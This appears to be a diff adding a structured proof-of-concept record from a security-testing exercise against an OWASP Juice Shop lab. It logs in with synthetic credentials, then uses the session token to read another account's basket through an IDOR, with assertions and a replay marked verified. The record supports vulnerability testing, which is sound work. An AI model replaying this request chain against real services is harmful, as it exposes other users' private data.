@@ -1,0 +1,121 @@
+{
+  "schema_version": "1.0",
+  "poc_id": "fec12cf9-cea2-45b7-bfaa-03b9aaf9a0d8",
+  "finding_id": "05a4e0bf-aab6-4cb0-8dc8-10760da7b7d7",
+  "asset_id": "d8162aaf-6c70-42ed-8e96-7ffa40104d0e",
+  "exercise_run_id": "66f67171-8704-4437-9b92-de4f9b4715af",
+  "vulnerability": {
+    "category": "business_logic",
+    "name": "Horizontal IDOR on basket (login -> cross-account read chain)",
+    "cwe": "CWE-639",
+    "mitre_attack_id": "T1190",
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
+    "cvss_score": 6.5
+  },
+  "auth": {
+    "required": true,
+    "login_step": "s1",
+    "session_type": "jwt"
+  },
+  "steps": [
+    {
+      "step_id": "s1",
+      "depends_on": [],
+      "method": "POST",
+      "url": "http://juice-shop.lab:3000/rest/user/login",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": {
+        "email": "synthetic.alice@juice-shop.lab",
+        "password": "lab-only-pass-1"
+      },
+      "timeout_ms": 5000,
+      "expected": {
+        "status": 200,
+        "json_path": "$.authentication.token",
+        "body_contains": null
+      },
+      "extract": {
+        "token": "$.authentication.token",
+        "basket_id": "$.authentication.bid"
+      }
+    },
+    {
+      "step_id": "s2",
+      "depends_on": [
+        "s1"
+      ],
+      "method": "GET",
+      "url": "http://juice-shop.lab:3000/rest/basket/2",
+      "headers": {
+        "Authorization": "Bearer {{s1.token}}"
+      },
+      "body": null,
+      "timeout_ms": 5000,
+      "expected": {
+        "status": 200,
+        "json_path": "$.data.UserId",
+        "body_contains": null
+      },
+      "extract": {}
+    }
+  ],
+  "evidence": {
+    "type": "cross_account",
+    "detail": "synthetic fixture: account A (basket 1) read basket 2 owned by account B",
+    "artifact_ref": "runs/66f67171-8704-4437-9b92-de4f9b4715af/idor-diff.json"
+  },
+  "assertions": {
+    "success": [
+      {
+        "step_id": "s2",
+        "subject": "json_path_value",
+        "op": "ne",
+        "value": 1,
+        "json_path": "$.data.UserId"
+      }
+    ],
+    "failure": [
+      {
+        "step_id": "s2",
+        "subject": "status",
+        "op": "eq",
+        "value": 401,
+        "json_path": null
+      },
+      {
+        "step_id": "s2",
+        "subject": "status",
+        "op": "eq",
+        "value": 403,
+        "json_path": null
+      }
+    ]
+  },
+  "control_check": {
+    "benign_request": {
+      "method": "GET",
+      "url": "http://juice-shop.lab:3000/rest/basket/1",
+      "headers": {
+        "Authorization": "Bearer {{s1.token}}"
+      }
+    },
+    "expected": {
+      "status": 200,
+      "body_contains": null
+    },
+    "auth_validated": true,
+    "target_reachable": true,
+    "timeout_ms": 5000,
+    "result": "passed"
+  },
+  "replay": {
+    "status": "verified",
+    "result": "vulnerable",
+    "control_check": "passed",
+    "verified_at": "2026-12-14T09:12:30Z",
+    "verifier": "two_account"
+  },
+  "created_at": "2026-12-14T09:12:35Z"
+}
